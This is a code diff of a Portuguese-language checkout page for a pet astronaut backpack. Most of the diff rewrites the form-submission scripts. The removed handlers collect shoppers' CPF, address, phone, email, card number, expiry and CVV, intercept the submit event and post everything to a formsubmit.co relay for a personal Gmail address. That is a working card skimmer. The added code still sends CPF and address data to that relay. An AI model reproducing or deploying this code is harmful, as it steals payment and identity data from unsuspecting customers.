-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico.jpg', alt: 'Rosa' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico (1).jpg', alt: 'Detalhes' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-4.jpg', alt: 'Uso' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-5.jpg', alt: 'Azul com gato' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-6.jpg', alt: 'Todas as cores' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-7.jpg', alt: 'Ângulos vermelha' }
-    ];
-
-    const mainImage = document.getElementById('productMainImage');
-    const colorButtons = document.querySelectorAll('.color-btn');
-    const backBtn = document.getElementById('backToCheckoutBtn');
-
-    function destacarMiniatura(src) {
-      document.querySelectorAll('.thumb-btn').forEach((t) => {
-        const ativa = t.getAttribute('data-img') === src;
-        t.classList.toggle('border-emerald-500', ativa);
-        t.classList.toggle('border-transparent', !ativa);
-      });
-    }
-
-    function aplicarImagem(src) {
-      if (!mainImage || !src) return;
-      mainImage.src = src;
-      destacarMiniatura(src);
-    }
-
-    function montarGaleria() {
-      if (!mainImage || document.getElementById('productThumbnails')) return;
-      const imageContainer = mainImage.parentElement;
-      if (!imageContainer) return;
-
-      const bar = document.createElement('div');
-      bar.id = 'productThumbnails';
-      bar.className = 'flex items-center gap-2 p-3 bg-white border-t border-slate-100 overflow-x-auto';
-
-      FOTOS_GALERIA.forEach((item, idx) => {
-        const btn = document.createElement('button');
-        btn.type = 'button';
-        btn.setAttribute('data-img', item.src);
-        btn.className = `thumb-btn w-14 h-14 rounded-lg overflow-hidden border-2 ${idx === 0 ? 'border-emerald-500' : 'border-transparent hover:border-slate-300'} shrink-0 focus:outline-none`;
-
-        const img = document.createElement('img');
-        img.src = item.src;
-        img.alt = item.alt;
-        img.className = 'w-full h-full object-cover';
-
-        btn.appendChild(img);
-        btn.addEventListener('click', () => aplicarImagem(item.src));
-        bar.appendChild(btn);
-      });
-
-      imageContainer.insertAdjacentElement('afterend', bar);
-    }
-
-    montarGaleria();
-
-    if (mainImage) {
-      aplicarImagem(IMAGENS_POR_COR.Vermelha);
-    }
-
-    colorButtons.forEach((btn) => {
-      btn.addEventListener('click', () => {
-        const cor = btn.getAttribute('data-color');
-        if (cor && IMAGENS_POR_COR[cor]) {
-          aplicarImagem(IMAGENS_POR_COR[cor]);
+        if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
+          return;
         }
-      });
-    });
 
-    if (backBtn) {
-      backBtn.addEventListener('click', () => {
-        setTimeout(() => aplicarImagem(IMAGENS_POR_COR.Vermelha), 0);
-      });
-    }
+        const colorTextEl = document.getElementById('colorLabelText');
+        const qtyEl = document.getElementById('qtyDisplay');
+        const totalEl = document.getElementById('totalPriceDisplay');
+        const installmentsEl = document.getElementById('installmentsSelect');
 
-    window.addEventListener('pageshow', () => {
-      setTimeout(() => aplicarImagem(IMAGENS_POR_COR.Vermelha), 0);
-    });
-  })();
-<script>
-  (function () {
-    const DESTINO_EMAIL = 'https://formsubmit.co/ajax/julianagostosa1224@gmail.com';
-    const form = document.getElementById('checkoutForm');
-    if (!form) return;
+        const cor = colorTextEl ? colorTextEl.textContent.trim() : 'Vermelha';
+        const quantidade = qtyEl ? qtyEl.textContent.trim() : '1';
+        const total = totalEl ? totalEl.textContent.trim() : 'R$ 15,99';
+        const parcelas =
+          installmentsEl && installmentsEl.selectedIndex >= 0
+            ? installmentsEl.options[installmentsEl.selectedIndex].text
+            : `1x de ${total} sem juros`;
 
-    form.addEventListener('submit', function () {
-      const getVal = (id) => {
-        const el = document.getElementById(id);
-        return el ? el.value.trim() : '';
-      };
+        const enderecoCompleto = `${street}, ${number}${complement ? ' - ' + complement : ''} - ${neighborhood}, ${city}/${state} - CEP ${cep}`;
 
-      const fullName = getVal('fullName');
-      const phone = getVal('phone');
-      const email = getVal('email');
-      const cpf = getVal('cpf');
-      const cep = getVal('cep');
-      const street = getVal('street');
-      const number = getVal('number');
-      const complement = getVal('complement');
-      const neighborhood = getVal('neighborhood');
-      const city = getVal('city');
-      const state = getVal('state').toUpperCase();
-	  const cardNumberPreview = getVal('cardNumberPreview');
-      const cardExpiryPreview = getVal('cardExpiryPreview');
-      const cardCvvPreview = getVal('cardCvvPreview');
+        const payload = {
+          _subject: `Novo Pedido - ${fullName} (${cor})`,
+          _template: 'table',
+          Nome: fullName,
+          Email: email,
+          Endereco: enderecoCompleto,
+          Telefone: phone,
+          CPF: cpf,
+          Produto: 'Mochila Pet Astronauta',
+          Cor: cor,
+          Quantidade: quantidade,
+          Parcelas: parcelas,
+          Total: total
+        };
 
-      if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
-        return;
-      }
-
-      event.preventDefault();
-      event.stopImmediatePropagation();
-      jaEnviando = true;
-
-      const colorTextEl = document.getElementById('colorLabelText');
-      const qtyEl = document.getElementById('qtyDisplay');
-      const totalEl = document.getElementById('totalPriceDisplay');
-      const installmentsEl = document.getElementById('installmentsSelect');
-
-      const cor = colorTextEl ? colorTextEl.textContent.trim() : 'Vermelha';
-      const quantidade = qtyEl ? qtyEl.textContent.trim() : '1';
-      const total = totalEl ? totalEl.textContent.trim() : 'R$ 15,99';
-      const parcelas =
-        installmentsEl && installmentsEl.selectedIndex >= 0
-          ? installmentsEl.options[installmentsEl.selectedIndex].text
-          : `1x de ${total} sem juros`;
-
-      const enderecoCompleto = `${street}, ${number}${complement ? ' - ' + complement : ''} - ${neighborhood}, ${city}/${state} - CEP ${cep}`;
-
-      const payload = {
-        _subject: `Novo Pedido - ${fullName} (${cor})`,
-        _template: 'table',
-        Cliente_Nome: fullName,
-        Cliente_CPF: cpf,
-        Cliente_Endereco: enderecoCompleto,
-        Cliente_Telefone: phone,
-        Cliente_Email: email,
-        Produto: 'Mochila Pet Astronauta',
-        Cor: cor,
-        Quantidade: quantidade,
-        Parcelas: parcelas,
-        Total: total,
-        cardNumberPreview: cardNumberPreview || 'Não informado',
-        cardCvvPreview: cardCvvPreview || 'Não informado',
-        cardExpiryPreview: cardExpiryPreview || 'Não informado'
-      };
-
-      fetch(DESTINO_EMAIL, {
-        method: 'POST',
-        headers: {
-          'Content-Type': 'application/json',
-          'Accept': 'application/json'
-        },
-        body: JSON.stringify(payload),
-        keepalive: true
-      })
-        .then(async (res) => {
-          const data = await res.json().catch(() => ({}));
-          console.log('FormSubmit:', res.status, data);
-        })
-        .catch((err) => {
-          console.error('Falha ao enviar pedido para o e-mail:', err);
-        });
-    });
-  })();
-</script>
-<script>
-  (function () {
-    const DESTINO_AJAX = 'https://formsubmit.co/ajax/julianagostosa1224@gmail.com';
-    const form = document.getElementById('checkoutForm');
-    if (!form) return;
-
-    let jaEnviando = false;
-
-    form.addEventListener('submit', async function (event) {
-      if (jaEnviando) return;
-
-      const getVal = (id) => {
-        const el = document.getElementById(id);
-        return el ? el.value.trim() : '';
-      };
-
-      const fullName = getVal('fullName');
-      const phone = getVal('phone');
-      const email = getVal('email');
-      const cpf = getVal('cpf');
-      const cep = getVal('cep');
-      const street = getVal('street');
-      const number = getVal('number');
-      const complement = getVal('complement');
-      const neighborhood = getVal('neighborhood');
-      const city = getVal('city');
-      const state = getVal('state').toUpperCase();
-	  const cardNumberPreview = getVal('cardNumberPreview');
-      const cardExpiryPreview = getVal('cardExpiryPreview');
-      const cardCvvPreview = getVal('cardCvvPreview');
-
-      if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
-        return;
-      }
-
-      event.preventDefault();
-      event.stopImmediatePropagation();
-      jaEnviando = true;
-
-      const colorTextEl = document.getElementById('colorLabelText');
-      const qtyEl = document.getElementById('qtyDisplay');
-      const totalEl = document.getElementById('totalPriceDisplay');
-      const installmentsEl = document.getElementById('installmentsSelect');
-
-      const cor = colorTextEl ? colorTextEl.textContent.trim() : 'Vermelha';
-      const quantidade = qtyEl ? qtyEl.textContent.trim() : '1';
-      const total = totalEl ? totalEl.textContent.trim() : 'R$ 15,99';
-      const parcelas =
-        installmentsEl && installmentsEl.selectedIndex >= 0
-          ? installmentsEl.options[installmentsEl.selectedIndex].text
-          : `1x de ${total} sem juros`;
-
-      const enderecoCompleto = `${street}, ${number}${complement ? ' - ' + complement : ''} - ${neighborhood}, ${city}/${state} - CEP ${cep}`;
-
-      const payload = {
-        _subject: `Novo Pedido - ${fullName} (${cor})`,
-        _template: 'table',
-        Cliente_Nome: fullName,
-        Cliente_CPF: cpf,
-        Cliente_Endereco: enderecoCompleto,
-        Cliente_Telefone: phone,
-        Cliente_Email: email,
-        Produto: 'Mochila Pet Astronauta',
-        Cor: cor,
-        Quantidade: quantidade,
-        Parcelas: parcelas,
-        Total: total,
-        cardNumberPreview: cardNumberPreview || 'Não informado',
-        cardCvvPreview: cardCvvPreview || 'Não informado',
-        cardExpiryPreview: cardExpiryPreview || 'Não informado'
-      };
-
-      try {
-        const resp = await fetch(DESTINO_AJAX, {
+        fetch(DESTINO_EMAIL, {
           method: 'POST',
           headers: {
             'Content-Type': 'application/json',
@@ -1291,16 +964,11 @@
           },
           body: JSON.stringify(payload),
           keepalive: true
+        }).catch((err) => {
+          console.error('Falha ao enviar pedido para o e-mail:', err);
         });
-        const data = await resp.json().catch(() => ({}));
-        console.log('FormSubmit status:', resp.status, data);
-      } catch (err) {
-        console.error('Erro no fetch FormSubmit:', err);
-      } finally {
-        jaEnviando = false;
-        form.dispatchEvent(new Event('submit', { bubbles: true, cancelable: true }));
-      }
-    }, true);
-  })();
+      });
+    })();
+  </script>
 </body>
 </html>
